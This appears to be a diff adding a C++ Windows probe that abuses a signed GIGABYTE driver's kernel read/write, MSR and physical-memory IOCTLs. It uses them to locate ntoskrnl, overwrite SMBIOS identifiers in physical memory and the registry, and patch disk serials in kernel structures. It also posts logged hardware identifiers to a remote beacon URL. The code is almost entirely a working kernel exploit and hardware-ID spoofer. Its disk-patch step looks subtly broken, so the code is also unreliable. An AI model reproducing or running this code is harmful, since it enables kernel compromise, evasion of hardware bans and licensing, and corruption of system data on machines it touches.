@@ -1,0 +1,594 @@
+// language: C++, file: s4probe.cpp, target: Windows x64 (mingw-w64 static, console)
+// Step 4 probe for GIGABYTE etdrv.sys:
+//   a) ntoskrnl base = LSTAR - 0x6B8C40 (KiSystemCall64 RVA from ntkrnlmp.pdb); verify MZ + module list walk
+//   b) SMBIOS: read WmipSMBiosTablePhysicalAddress/Length/VersionInfo, map the physical table via
+//      0xc3502004, patch Type 1/2/4, verify physical + RSMB + registry SMBiosData; WMI verified by workflow
+//   c) disk serial: PhysicalDriveN handle -> FILE_OBJECT (SystemExtendedHandleInformation) ->
+//      DeviceObject -> DriverObject/DeviceExtension, search cached serial, patch, re-query StorageQuery
+//   d) dxgkrnl: collect module bases only (structure work offline)
+// Kernel read/write primitive: 0xc3502808 memcpy {u64 dst, u64 src, u32 size}.
+#include <windows.h>
+#include <winioctl.h>
+#include <winhttp.h>
+#include <cstdio>
+#include <cstdarg>
+#include <cstdint>
+#include <cstring>
+#include <string>
+#include <vector>
+#include <algorithm>
+
+static std::string g_beacon;
+static FILE* g_out = nullptr;
+
+static void BeaconPost(const char* body) {
+    if (g_beacon.empty()) return;
+    std::wstring w(g_beacon.begin(), g_beacon.end());
+    URL_COMPONENTS uc{}; uc.dwStructSize = sizeof(uc);
+    wchar_t host[256] = L""; wchar_t path[1024] = L"";
+    uc.lpszHostName = host; uc.dwHostNameLength = 255;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 1023;
+    if (!WinHttpCrackUrl(w.c_str(), (DWORD)w.size(), 0, &uc)) return;
+    std::wstring req = path;
+    if (uc.lpszExtraInfo && uc.dwExtraInfoLength) req.append(uc.lpszExtraInfo, uc.dwExtraInfoLength);
+    if (req.empty()) req = L"/";
+    for (int attempt = 0; attempt < 2; attempt++) {
+        HINTERNET hS = WinHttpOpen(L"s4probe/1.0", WINHTTP_ACCESS_TYPE_NO_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+        if (!hS) return;
+        WinHttpSetTimeouts(hS, 3000, 3000, 3000, 5000);
+        HINTERNET hC = WinHttpConnect(hS, host, uc.nPort, 0);
+        bool ok = false;
+        if (hC) {
+            HINTERNET hR = WinHttpOpenRequest(hC, L"POST", req.c_str(), nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, 0);
+            if (hR) {
+                DWORD len = (DWORD)strlen(body);
+                if (WinHttpSendRequest(hR, L"Content-Type: text/plain; charset=utf-8\r\n", (DWORD)-1L, (LPVOID)body, len, len, 0) && WinHttpReceiveResponse(hR, nullptr)) ok = true;
+                WinHttpCloseHandle(hR);
+            }
+            WinHttpCloseHandle(hC);
+        }
+        WinHttpCloseHandle(hS);
+        if (ok) return;
+        Sleep(120);
+    }
+}
+
+// Log: stdout + file + beacon. LogF: stdout + file only (bulky output).
+static void LogV(bool beacon, const char* fmt, va_list ap) {
+    char buf[2048]; vsnprintf(buf, sizeof(buf), fmt, ap);
+    fputs(buf, stdout); fputs("\n", stdout); fflush(stdout);
+    if (g_out) { fputs(buf, g_out); fputs("\n", g_out); fflush(g_out); }
+    if (beacon) BeaconPost(buf);
+}
+static void Log(const char* fmt, ...) { va_list ap; va_start(ap, fmt); LogV(true, fmt, ap); va_end(ap); }
+static void LogF(const char* fmt, ...) { va_list ap; va_start(ap, fmt); LogV(false, fmt, ap); va_end(ap); }
+
+static std::string Hex(const uint8_t* p, size_t n) {
+    static const char* H = "0123456789abcdef";
+    std::string s; s.reserve(n * 3);
+    for (size_t i = 0; i < n; i++) { if (i) s += ' '; s += H[p[i] >> 4]; s += H[p[i] & 15]; }
+    return s;
+}
+static std::string W2U(const std::wstring& w) {
+    if (w.empty()) return std::string();
+    int need = WideCharToMultiByte(CP_UTF8, 0, w.c_str(), (int)w.size(), nullptr, 0, nullptr, nullptr);
+    std::string s; s.resize(need > 0 ? need : 0);
+    if (need > 0) WideCharToMultiByte(CP_UTF8, 0, w.c_str(), (int)w.size(), &s[0], need, nullptr, nullptr);
+    return s;
+}
+
+// ---------------- driver ----------------
+static const wchar_t* SVC = L"spufme_s4probe";
+static const wchar_t* STAGED = L"C:\\Windows\\Temp\\spufme_s4probe.sys";
+static bool LoadDrv(const std::wstring& src) {
+    if (!CopyFileW(src.c_str(), STAGED, FALSE)) {
+        DWORD e = GetLastError();
+        Log("driver copy skipped err=%lu", e);
+    }
+    SC_HANDLE scm = OpenSCManagerW(nullptr, nullptr, SC_MANAGER_ALL_ACCESS);
+    if (!scm) { Log("OpenSCManager err=%lu", GetLastError()); return false; }
+    SC_HANDLE h = CreateServiceW(scm, SVC, SVC, SERVICE_ALL_ACCESS, SERVICE_KERNEL_DRIVER, SERVICE_DEMAND_START,
+                                 SERVICE_ERROR_NORMAL, STAGED, nullptr, nullptr, nullptr, nullptr, nullptr);
+    if (!h) {
+        DWORD e = GetLastError();
+        if (e == ERROR_SERVICE_EXISTS) h = OpenServiceW(scm, SVC, SERVICE_ALL_ACCESS);
+        if (!h) { Log("CreateService/OpenService err=%lu", e); CloseServiceHandle(scm); return false; }
+    }
+    BOOL ok = StartServiceW(h, 0, nullptr);
+    DWORD e = GetLastError();
+    Log("StartService ok=%d err=%lu", ok ? 1 : 0, ok ? 0 : e);
+    CloseServiceHandle(h); CloseServiceHandle(scm);
+    return ok != 0 || e == ERROR_SERVICE_ALREADY_RUNNING;
+}
+
+#pragma pack(push, 8)
+struct MsrPacket { uint32_t op; uint32_t msr; uint64_t value; };
+struct MapPacket { uint32_t iftype; uint32_t bus; uint64_t addr; uint32_t space; uint32_t length; };
+struct CopyPacket { uint64_t dst; uint64_t src; uint32_t size; uint32_t pad; };
+#pragma pack(pop)
+
+static bool IsKernelVa(uint64_t va) { return (va >> 48) == 0xFFFF && va != 0xFFFFFFFFFFFFFFFFULL; }
+
+static bool KRead(HANDLE dev, uint64_t va, void* dst, uint32_t size) {
+    CopyPacket in{}; in.dst = (uint64_t)(uintptr_t)dst; in.src = va; in.size = size;
+    uint8_t out[24]; DWORD ret = 0; SetLastError(0);
+    return DeviceIoControl(dev, 0xC3502808, &in, sizeof(in), out, sizeof(out), &ret, nullptr) != 0;
+}
+static bool KWrite(HANDLE dev, uint64_t va, const void* src, uint32_t size) {
+    CopyPacket in{}; in.dst = va; in.src = (uint64_t)(uintptr_t)src; in.size = size;
+    uint8_t out[24]; DWORD ret = 0; SetLastError(0);
+    return DeviceIoControl(dev, 0xC3502808, &in, sizeof(in), out, sizeof(out), &ret, nullptr) != 0;
+}
+static bool KRead64(HANDLE dev, uint64_t va, uint64_t& v) { v = 0; if (!IsKernelVa(va)) return false; return KRead(dev, va, &v, 8); }
+static bool KRead32(HANDLE dev, uint64_t va, uint32_t& v) { v = 0; if (!IsKernelVa(va)) return false; return KRead(dev, va, &v, 4); }
+
+static uint64_t ReadMsr(HANDLE dev, uint32_t msr) {
+    MsrPacket in{}; in.op = 1; in.msr = msr;
+    uint8_t out[16] = {}; DWORD ret = 0;
+    if (!DeviceIoControl(dev, 0xC3502580, &in, 16, out, 16, &ret, nullptr)) return 0;
+    uint64_t v = 0; memcpy(&v, out + 8, 8); return v;
+}
+
+static uint64_t MapPhys(HANDLE dev, uint64_t phys, uint32_t len, DWORD& errOut) {
+    MapPacket in{}; in.iftype = 0; in.bus = 0; in.addr = phys; in.space = 0; in.length = len;
+    uint8_t out[24] = {}; DWORD ret = 0; SetLastError(0);
+    BOOL ok = DeviceIoControl(dev, 0xC3502004, &in, sizeof(in), out, sizeof(out), &ret, nullptr);
+    errOut = ok ? 0 : GetLastError();
+    uint64_t va = 0; if (ok) memcpy(&va, out, 8);
+    return ok ? va : 0;
+}
+static bool UnmapPhys(HANDLE dev, uint64_t va) {
+    uint8_t out[8]; DWORD ret = 0;
+    return DeviceIoControl(dev, 0xC3502008, &va, 8, out, 8, &ret, nullptr) != 0;
+}
+
+// ---------------- RAM map for containment checks ----------------
+static std::vector<std::pair<uint64_t, uint64_t>> g_ram;
+static void LoadRamMap() {
+    HKEY hk;
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, L"HARDWARE\\RESOURCEMAP\\System Resources\\Physical Memory", 0, KEY_READ, &hk) != ERROR_SUCCESS) return;
+    DWORD sz = 0, type = 0;
+    if (RegQueryValueExW(hk, L".Translated", nullptr, &type, nullptr, &sz) != ERROR_SUCCESS || sz < 32) { RegCloseKey(hk); return; }
+    std::vector<uint8_t> buf(sz);
+    if (RegQueryValueExW(hk, L".Translated", nullptr, &type, buf.data(), &sz) != ERROR_SUCCESS) { RegCloseKey(hk); return; }
+    RegCloseKey(hk);
+    const uint8_t* p = buf.data(); const uint8_t* end = p + buf.size();
+    uint32_t count = *(const uint32_t*)p; p += 4;
+    if (count == 0 || count > 64) return;
+    for (uint32_t i = 0; i < count && p + 16 <= end; i++) {
+        p += 8; if (p + 8 > end) break;
+        uint32_t n = *(const uint32_t*)(p + 4); p += 8;
+        if (n > 100000) break;
+        for (uint32_t j = 0; j < n; j++) {
+            if (p + 20 > end) break;
+            const uint8_t* d = p; p += 20;
+            if (d[0] == 3) {
+                uint64_t s = *(const uint64_t*)(d + 4); uint32_t l = *(const uint32_t*)(d + 12);
+                if (l > 0) g_ram.push_back({ s, (uint64_t)l });
+            }
+        }
+    }
+}
+static bool InRam(uint64_t phys, uint64_t len) {
+    for (auto& r : g_ram) if (phys >= r.first && phys + len <= r.first + r.second) return true;
+    return false;
+}
+
+// ---------------- module list walk ----------------
+struct ModInfo { std::wstring name; uint64_t base; uint32_t size; };
+static std::vector<ModInfo> WalkModules(HANDLE dev, uint64_t kbase) {
+    std::vector<ModInfo> mods;
+    uint64_t head = kbase + 0xEF5230; // PsLoadedModuleList
+    uint64_t flink = 0;
+    if (!KRead64(dev, head, flink)) { Log("MODLIST: cannot read PsLoadedModuleList head"); return mods; }
+    uint64_t cur = flink;
+    for (int i = 0; i < 1024 && cur && cur != head; i++) {
+        if (!IsKernelVa(cur)) break;
+        uint8_t ent[0x70];
+        if (!KRead(dev, cur, ent, sizeof(ent))) { Log("MODLIST: read failed at entry %d va=0x%llX", i, (unsigned long long)cur); break; }
+        uint64_t next = *(uint64_t*)(ent + 0x00);
+        uint64_t dllBase = *(uint64_t*)(ent + 0x30);
+        uint32_t sizeOfImage = *(uint32_t*)(ent + 0x40);
+        uint16_t nameLen = *(uint16_t*)(ent + 0x58);
+        uint64_t nameBuf = *(uint64_t*)(ent + 0x60);
+        std::wstring name;
+        if (nameLen > 0 && nameLen <= 256 && IsKernelVa(nameBuf)) {
+            wchar_t wb[130] = {}; uint16_t rd = nameLen < 256 ? nameLen : 256;
+            if (KRead(dev, nameBuf, wb, rd)) name.assign(wb, rd / 2);
+        }
+        mods.push_back({ name, dllBase, sizeOfImage });
+        cur = next;
+    }
+    return mods;
+}
+
+// ---------------- SMBIOS ----------------
+struct SmbInfo { bool ok = false; int type1 = -1, type2 = -1, type4 = -1; };
+static size_t SmbStrOff(const std::vector<uint8_t>& t, size_t strStart, uint8_t idx, size_t& outLen) {
+    outLen = 0; if (idx == 0) return (size_t)-1;
+    size_t p = strStart; uint8_t cur = 1;
+    while (p < t.size()) {
+        size_t e = p; while (e < t.size() && t[e] != 0) e++;
+        if (cur == idx) { outLen = e - p; return p; }
+        cur++; p = e + 1;
+        if (p < t.size() && t[p] == 0) break;
+    }
+    return (size_t)-1;
+}
+static SmbInfo WalkSmbios(const std::vector<uint8_t>& t) {
+    SmbInfo r;
+    size_t off = 0;
+    while (off + 4 <= t.size()) {
+        uint8_t type = t[off], slen = t[off + 1];
+        if (slen < 4) break;
+        size_t strStart = off + slen;
+        if (strStart > t.size()) break;
+        if (type == 1 && r.type1 < 0) r.type1 = (int)off;
+        else if (type == 2 && r.type2 < 0) r.type2 = (int)off;
+        else if (type == 4 && r.type4 < 0) r.type4 = (int)off;
+        if (type == 127) { r.ok = true; break; }
+        size_t next = strStart;
+        while (next + 1 < t.size() && !(t[next] == 0 && t[next + 1] == 0)) next++;
+        next += 2;
+        if (next <= off) break;
+        off = next;
+    }
+    return r;
+}
+static std::string GuidStr(const uint8_t* u) {
+    char b[64];
+    snprintf(b, sizeof(b), "%08X-%04X-%04X-%02X%02X-%02X%02X%02X%02X%02X%02X",
+        *(const uint32_t*)u, *(const uint16_t*)(u + 4), *(const uint16_t*)(u + 6),
+        u[8], u[9], u[10], u[11], u[12], u[13], u[14], u[15]);
+    return b;
+}
+static void SmbSummary(const char* label, const std::vector<uint8_t>& t, const SmbInfo& si) {
+    std::string uuid = "?", t1ser = "?", t1sku = "?", t2ser = "?", t4ser = "?";
+    if (si.type1 >= 0) {
+        const uint8_t* p = t.data() + si.type1;
+        uuid = GuidStr(p + 0x08);
+        size_t l = 0, o;
+        o = SmbStrOff(t, si.type1 + p[1], p[0x19], l); if (o != (size_t)-1) t1ser.assign((const char*)t.data() + o, l);
+        o = SmbStrOff(t, si.type1 + p[1], p[0x18], l); if (o != (size_t)-1) t1sku.assign((const char*)t.data() + o, l);
+    }
+    if (si.type2 >= 0) {
+        const uint8_t* p = t.data() + si.type2;
+        size_t l = 0, o = SmbStrOff(t, si.type2 + p[1], p[0x07], l);
+        if (o != (size_t)-1) t2ser.assign((const char*)t.data() + o, l);
+    }
+    if (si.type4 >= 0) {
+        const uint8_t* p = t.data() + si.type4;
+        size_t l = 0, o = SmbStrOff(t, si.type4 + p[1], p[0x20], l);
+        if (o != (size_t)-1) t4ser.assign((const char*)t.data() + o, l);
+    }
+    Log("%s uuid=%s t1serial=%s t1sku=%s t2serial=%s t4serial=%s", label, uuid.c_str(), t1ser.c_str(), t1sku.c_str(), t2ser.c_str(), t4ser.c_str());
+}
+static std::string SpoofSameLen(const std::string& in) {
+    static const char* H = "0123456789ABCDEF";
+    std::string s = in;
+    for (auto& c : s) {
+        if (c >= '0' && c <= '9') c = H[15 - (c - '0')];
+        else if (c >= 'A' && c <= 'F') c = H[15 - (c - 'A')];
+        else if (c >= 'a' && c <= 'f') c = (char)tolower(H[15 - (c - 'a')]);
+    }
+    return s;
+}
+
+static void StepSmbios(HANDLE dev, uint64_t kbase) {
+    Log("--- SMBIOS ---");
+    uint64_t phys = 0; uint32_t len = 0, ver = 0;
+    if (!KRead64(dev, kbase + 0xFD70E8, phys) || !KRead32(dev, kbase + 0xFD7038, len) || !KRead32(dev, kbase + 0xFD7064, ver)) {
+        Log("SMBIOS: failed reading WmipSMBios* globals"); return;
+    }
+    Log("SMBIOS: WmipSMBiosTablePhysicalAddress=0x%llX Length=%u VersionInfo=0x%08X", (unsigned long long)phys, len, ver);
+    if (!phys || !len || len > 0x10000) { Log("SMBIOS: invalid globals; abort"); return; }
+
+    // RSMB raw
+    UINT rsz = GetSystemFirmwareTable('RSMB', 0, nullptr, 0);
+    std::vector<uint8_t> rraw(rsz);
+    if (rsz <= 8 || GetSystemFirmwareTable('RSMB', 0, rraw.data(), rsz) != rsz) { Log("SMBIOS: RSMB query failed sz=%u", rsz); return; }
+    uint32_t rlen = *(uint32_t*)(rraw.data() + 4);
+    if (8 + (size_t)rlen > rraw.size()) { Log("SMBIOS: bad RSMB length %u", rlen); return; }
+    std::vector<uint8_t> orig(rraw.begin() + 8, rraw.begin() + 8 + rlen);
+    SmbInfo si = WalkSmbios(orig);
+    Log("SMBIOS: RSMB raw=%u table_len=%u type1@%d type2@%d type4@%d", rsz, rlen, si.type1, si.type2, si.type4);
+    SmbSummary("SMBIOS BEFORE", orig, si);
+
+    // map physical table
+    uint32_t mapLen = (uint32_t)(((phys & 0xFFF) + len + 0xFFF) & ~0xFFFULL);
+    if (mapLen < 0x1000) mapLen = 0x1000;
+    DWORD me = 0;
+    uint64_t va = MapPhys(dev, phys, mapLen, me);
+    if (!va) { Log("SMBIOS: map phys 0x%llX len 0x%X FAIL err=%lu", (unsigned long long)phys, mapLen, me); return; }
+    Log("SMBIOS: mapped phys=0x%llX len=0x%X -> va=0x%llX inRam=%d", (unsigned long long)phys, mapLen, (unsigned long long)va, InRam(phys, len) ? 1 : 0);
+    std::vector<uint8_t> physCopy(len);
+    memcpy(physCopy.data(), (const void*)(uintptr_t)va, len);
+    Log("SMBIOS: phys copy matches RSMB table: %d (phys head=[%s])", memcmp(physCopy.data(), orig.data(), len) == 0 ? 1 : 0, Hex(physCopy.data(), 32 < len ? 32 : len).c_str());
+
+    // build patched table
+    std::vector<uint8_t> patched = orig;
+    SmbInfo ps = WalkSmbios(patched);
+    if (ps.type1 < 0) { Log("SMBIOS: no type 1; abort patch"); UnmapPhys(dev, va); return; }
+    uint8_t newUuid[16] = { 0x44,0x33,0x22,0x11, 0x66,0x55, 0x88,0x77, 0x99,0xaa, 0xbb,0xcc,0xdd,0xee,0xff,0x01 };
+    memcpy(&patched[ps.type1 + 0x08], newUuid, 16);
+    auto patchStr = [&](int typeOff, uint8_t idxField) -> std::string {
+        if (typeOff < 0) return "";
+        uint8_t idx = patched[typeOff + idxField];
+        if (!idx) return "";
+        size_t l = 0, o = SmbStrOff(patched, typeOff + patched[typeOff + 1], idx, l);
+        if (o == (size_t)-1) return "";
+        std::string cur((const char*)patched.data() + o, l);
+        std::string rep = SpoofSameLen(cur);
+        if (rep.empty()) rep = cur;
+        memcpy(&patched[o], rep.data(), l);
+        return rep;
+    };
+    std::string repT1ser = patchStr(ps.type1, 0x19), repT1sku = patchStr(ps.type1, 0x18);
+    std::string repT2ser = patchStr(ps.type2, 0x07), repT4ser = patchStr(ps.type4, 0x20);
+    Log("SMBIOS planned: uuid=44332211-5566-7788-99AA-BBCCDDEEFF01 t1serial=%s t1sku=%s t2serial=%s t4serial=%s",
+        repT1ser.c_str(), repT1sku.c_str(), repT2ser.c_str(), repT4ser.c_str());
+
+    if (!InRam(phys, len)) { Log("SMBIOS: table phys outside RAM ranges - write skipped"); UnmapPhys(dev, va); return; }
+    // write patched table into the mapped physical view
+    memcpy((void*)(uintptr_t)va, patched.data(), len);
+    // physical re-read from mapping
+    std::vector<uint8_t> reRead(len);
+    memcpy(reRead.data(), (const void*)(uintptr_t)va, len);
+    Log("SMBIOS VERIFY physical: re-read matches patched=%d", memcmp(reRead.data(), patched.data(), len) == 0 ? 1 : 0);
+
+    // RSMB re-query after write
+    UINT r2sz = GetSystemFirmwareTable('RSMB', 0, nullptr, 0);
+    std::vector<uint8_t> r2(r2sz);
+    if (r2sz > 8 && GetSystemFirmwareTable('RSMB', 0, r2.data(), r2sz) == r2sz) {
+        uint32_t l2 = *(uint32_t*)(r2.data() + 4);
+        if (8 + (size_t)l2 <= r2.size()) {
+            std::vector<uint8_t> t2(r2.begin() + 8, r2.begin() + 8 + l2);
+            SmbInfo s2 = WalkSmbios(t2);
+            Log("SMBIOS VERIFY RSMB: raw=%u matches_patched=%d", r2sz, (l2 == len && memcmp(t2.data(), patched.data(), len) == 0) ? 1 : 0);
+            SmbSummary("SMBIOS AFTER-RSMB", t2, s2);
+        }
+    } else Log("SMBIOS VERIFY RSMB: re-query failed");
+
+    // registry SMBiosData
+    {
+        HKEY hk;
+        const wchar_t* path = L"SYSTEM\\CurrentControlSet\\Services\\mssmbios\\Data";
+        if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, path, 0, KEY_READ | KEY_WRITE, &hk) == ERROR_SUCCESS) {
+            DWORD sz = 0, type = 0;
+            LONG r = RegQueryValueExW(hk, L"SMBiosData", nullptr, &type, nullptr, &sz);
+            if (r == ERROR_SUCCESS && sz > 8) {
+                std::vector<uint8_t> regv(sz);
+                if (RegQueryValueExW(hk, L"SMBiosData", nullptr, &type, regv.data(), &sz) == ERROR_SUCCESS) {
+                    bool eqOrig = (sz == rraw.size() && memcmp(regv.data(), rraw.data(), sz) == 0);
+                    bool eqTab = (sz == len && memcmp(regv.data(), orig.data(), sz) == 0);
+                    Log("SMBIOS REG: SMBiosData size=%lu eq_before_raw=%d eq_before_table=%d head=[%s]", (unsigned long)sz, eqOrig ? 1 : 0, eqTab ? 1 : 0, Hex(regv.data(), 24 < sz ? 24 : sz).c_str());
+                    std::vector<uint8_t> newreg;
+                    if (eqOrig) newreg = rraw, memcpy(&newreg[8], patched.data(), len);
+                    else if (eqTab) newreg = patched;
+                    else if (sz == rraw.size() && memcmp(regv.data() + 8, orig.data(), len) == 0) newreg = regv, memcpy(&newreg[8], patched.data(), len);
+                    if (!newreg.empty()) {
+                        LONG w = RegSetValueExW(hk, L"SMBiosData", 0, REG_BINARY, newreg.data(), (DWORD)newreg.size());
+                        std::vector<uint8_t> rb(newreg.size());
+                        DWORD rsz2 = (DWORD)rb.size();
+                        LONG rr = RegQueryValueExW(hk, L"SMBiosData", nullptr, &type, rb.data(), &rsz2);
+                        Log("SMBIOS REG PATCH: write=%ld readback_match=%d", w, (rr == ERROR_SUCCESS && rsz2 == newreg.size() && memcmp(rb.data(), newreg.data(), newreg.size()) == 0) ? 1 : 0);
+                    } else Log("SMBIOS REG: layout unknown - not patched");
+                }
+            } else Log("SMBIOS REG: SMBiosData value absent r=%ld sz=%lu", r, (unsigned long)sz);
+            RegCloseKey(hk);
+        } else Log("SMBIOS REG: mssmbios\\Data key not openable");
+    }
+    UnmapPhys(dev, va);
+}
+
+// ---------------- disk ----------------
+#define SystemExtendedHandleInformation 64
+struct HandleEntryEx {
+    void* Object; ULONG_PTR UniqueProcessId; ULONG_PTR HandleValue; ULONG GrantedAccess;
+    USHORT CreatorBackTraceIndex; USHORT ObjectTypeIndex; ULONG HandleAttributes; ULONG Reserved;
+};
+typedef LONG (WINAPI *pNtQSI)(ULONG, PVOID, ULONG, PULONG);
+
+static uint64_t FindFileObject(HANDLE h) {
+    HMODULE nt = GetModuleHandleW(L"ntdll.dll");
+    auto q = (pNtQSI)GetProcAddress(nt, "NtQuerySystemInformation");
+    if (!q) return 0;
+    ULONG sz = 1 << 20;
+    std::vector<uint8_t> buf;
+    for (int tries = 0; tries < 8; tries++) {
+        buf.resize(sz);
+        ULONG need = 0;
+        LONG st = q(SystemExtendedHandleInformation, buf.data(), sz, &need);
+        if (st == 0) break;
+        if ((ULONG)st == 0xC0000004) { sz = need ? need + 0x10000 : sz * 2; if (sz > (128u << 20)) return 0; continue; }
+        Log("FindFileObject: NtQuerySystemInformation status=0x%08lX", (unsigned long)st);
+        return 0;
+    }
+    auto* hdr = (ULONG_PTR*)buf.data();
+    ULONG_PTR n = hdr[0];
+    auto* e = (HandleEntryEx*)(buf.data() + 2 * sizeof(ULONG_PTR));
+    ULONG_PTR mypid = (ULONG_PTR)GetCurrentProcessId(), hv = (ULONG_PTR)h;
+    for (ULONG_PTR i = 0; i < n; i++) {
+        if (e[i].UniqueProcessId == mypid && e[i].HandleValue == hv) return (uint64_t)(uintptr_t)e[i].Object;
+    }
+    return 0;
+}
+
+static std::string DiskSerialProp(HANDLE h) {
+    STORAGE_PROPERTY_QUERY q{}; q.PropertyId = StorageDeviceProperty; q.QueryType = PropertyStandardQuery;
+    BYTE buf[1024] = {}; DWORD ret = 0;
+    if (!DeviceIoControl(h, IOCTL_STORAGE_QUERY_PROPERTY, &q, sizeof(q), buf, sizeof(buf), &ret, nullptr)) return "";
+    if (ret < sizeof(STORAGE_DEVICE_DESCRIPTOR)) return "";
+    auto* d = (STORAGE_DEVICE_DESCRIPTOR*)buf;
+    if (d->SerialNumberOffset == 0 || d->SerialNumberOffset >= ret) return "";
+    return std::string((char*)buf + d->SerialNumberOffset);
+}
+
+// search for needle in buffer; returns all offsets
+static std::vector<size_t> FindAll(const std::vector<uint8_t>& hay, const std::string& needle) {
+    std::vector<size_t> hits;
+    if (needle.empty() || hay.size() < needle.size()) return hits;
+    auto it = std::search(hay.begin(), hay.end(), needle.begin(), needle.end());
+    while (it != hay.end()) {
+        hits.push_back((size_t)(it - hay.begin()));
+        it = std::search(it + 1, hay.end(), needle.begin(), needle.end());
+    }
+    return hits;
+}
+
+static void DumpDeviceCtx(HANDLE dev, uint64_t devObjVa, int depth) {
+    for (int d = 0; d < depth && IsKernelVa(devObjVa); d++) {
+        uint8_t dobj[0x60]; if (!KRead(dev, devObjVa, dobj, sizeof(dobj))) { Log("DISK: KRead DEVICE_OBJECT 0x%llX failed", (unsigned long long)devObjVa); return; }
+        uint16_t type = *(uint16_t*)(dobj + 0x00), size = *(uint16_t*)(dobj + 0x02);
+        uint64_t driverObj = *(uint64_t*)(dobj + 0x08), attached = *(uint64_t*)(dobj + 0x18), ext = *(uint64_t*)(dobj + 0x40);
+        uint32_t devType = *(uint32_t*)(dobj + 0x48);
+        uint64_t drvStart = 0; uint32_t drvSize = 0; wchar_t drvName[64] = {};
+        if (IsKernelVa(driverObj)) {
+            uint8_t drv[0x80];
+            if (KRead(dev, driverObj, drv, sizeof(drv))) {
+                drvStart = *(uint64_t*)(drv + 0x18); drvSize = *(uint32_t*)(drv + 0x20);
+                uint16_t nl = *(uint16_t*)(drv + 0x38); uint64_t nb = *(uint64_t*)(drv + 0x40);
+                if (nl > 0 && nl <= 120 && IsKernelVa(nb)) KRead(dev, nb, drvName, nl);
+            }
+        }
+        Log("DISK devobj[%d] va=0x%llX type=%u size=0x%X devType=0x%X driver=0x%llX start=0x%llX size=0x%X name='%s' attached=0x%llX ext=0x%llX",
+            d, (unsigned long long)devObjVa, type, size, devType, (unsigned long long)driverObj, (unsigned long long)drvStart, drvSize, W2U(drvName).c_str(), (unsigned long long)attached, (unsigned long long)ext);
+        devObjVa = attached;
+    }
+}
+
+static void SearchExtForSerial(HANDLE dev, uint64_t extVa, const char* label, const std::string& serial) {
+    if (!IsKernelVa(extVa)) { Log("DISK %s ext invalid", label); return; }
+    const uint32_t EXT_LEN = 0x1000;
+    std::vector<uint8_t> ext(EXT_LEN, 0);
+    if (!KRead(dev, extVa, ext.data(), EXT_LEN)) { Log("DISK %s KRead ext 0x%llX failed", label, (unsigned long long)extVa); return; }
+    auto hits = FindAll(ext, serial);
+    // utf16 variant
+    std::string wser; for (char c : serial) { wser += c; wser += '\0'; }
+    auto whit = FindAll(ext, wser);
+    Log("DISK %s ext=0x%llX serial='%s' ascii_hits=%u utf16_hits=%u", label, (unsigned long long)extVa, serial.c_str(), (unsigned)hits.size(), (unsigned)whit.size());
+    for (size_t h : hits) {
+        size_t lo = h > 0x40 ? h - 0x40 : 0; size_t hi = std::min<size_t>(ext.size(), h + serial.size() + 0x20);
+        LogF("EXT[HIT ascii +0x%llX] ctx: %s", (unsigned long long)h, Hex(&ext[lo], hi - lo).c_str());
+    }
+    for (size_t h : whit) {
+        size_t lo = h > 0x40 ? h - 0x40 : 0; size_t hi = std::min<size_t>(ext.size(), h + wser.size() + 0x20);
+        LogF("EXT[HIT utf16 +0x%llX] ctx: %s", (unsigned long long)h, Hex(&ext[lo], hi - lo).c_str());
+    }
+    // dump first 0x100 bytes for layout reference
+    LogF("EXT[dump 0x100] %s", Hex(ext.data(), 0x100).c_str());
+}
+
+static void StepDisk(HANDLE dev) {
+    Log("--- DISK ---");
+    for (int i = 0; i < 4; i++) {
+        wchar_t path[64]; swprintf(path, 64, L"\\\\.\\PhysicalDrive%d", i);
+        HANDLE h = CreateFileW(path, 0, FILE_SHARE_READ | FILE_SHARE_WRITE, nullptr, OPEN_EXISTING, 0, nullptr);
+        if (h == INVALID_HANDLE_VALUE) { if (i < 2) Log("DISK Drive%d open failed err=%lu", i, GetLastError()); continue; }
+        std::string serial = DiskSerialProp(h);
+        Log("DISK Drive%d handle=0x%p serial='%s'", i, h, serial.c_str());
+        if (serial.empty()) { CloseHandle(h); continue; }
+        uint64_t fobj = FindFileObject(h);
+        Log("DISK Drive%d FILE_OBJECT=0x%llX", i, (unsigned long long)fobj);
+        if (IsKernelVa(fobj)) {
+            uint8_t fo[0x40]; if (KRead(dev, fobj, fo, sizeof(fo))) {
+                uint16_t ftype = *(uint16_t*)(fo + 0), fsize = *(uint16_t*)(fo + 2);
+                uint64_t dobj = *(uint64_t*)(fo + 0x08);
+                Log("DISK Drive%d FILE_OBJECT type=%u size=0x%X DeviceObject=0x%llX", i, ftype, fsize, (unsigned long long)dobj);
+                DumpDeviceCtx(dev, dobj, 4);
+                if (IsKernelVa(dobj)) {
+                    uint8_t dobjRaw[0x60];
+                    if (KRead(dev, dobj, dobjRaw, sizeof(dobjRaw))) {
+                        uint64_t ext = *(uint64_t*)(dobjRaw + 0x40);
+                        SearchExtForSerial(dev, ext, "fdo", serial);
+                        // try patch in extension if ASCII hit found
+                        if (IsKernelVa(ext)) {
+                            std::vector<uint8_t> extb(0x1000, 0);
+                            if (KRead(dev, ext, extb.data(), 0x1000)) {
+                                auto hits = FindAll(extb, serial);
+                                std::string spoof = SpoofSameLen(serial);
+                                if (!hits.empty()) {
+                                    size_t off = hits[0];
+                                    std::vector<uint8_t> nb(serial.begin(), serial.end()); nb.push_back(0);
+                                    bool w = KWrite(dev, ext + off, nb.data(), (uint32_t)nb.size());
+                                    Log("DISK Drive%d PATCH ext+0x%llX -> '%s' write=%d", i, (unsigned long long)off, spoof.c_str(), w ? 1 : 0);
+                                    std::string after = DiskSerialProp(h);
+                                    Log("DISK Drive%d VERIFY StorageQuery serial='%s' expected='%s' => %s", i, after.c_str(), spoof.c_str(), after == spoof ? "PASS" : "FAIL");
+                                } else {
+                                    Log("DISK Drive%d: serial not found in first 0x1000 of FDO extension - no patch", i);
+                                }
+                            }
+                        }
+                    }
+                }
+            } else Log("DISK Drive%d KRead FILE_OBJECT failed", i);
+        }
+        CloseHandle(h);
+    }
+}
+
+int wmain(int argc, wchar_t** argv) {
+    std::wstring drv, outFile, tag = L"s4", beacon;
+    for (int i = 1; i < argc; i++) {
+        std::wstring a = argv[i];
+        auto val = [&](const wchar_t* key) -> std::wstring { std::wstring k = key; if (a.rfind(k, 0) == 0) return a.substr(k.size()); return L""; };
+        std::wstring v;
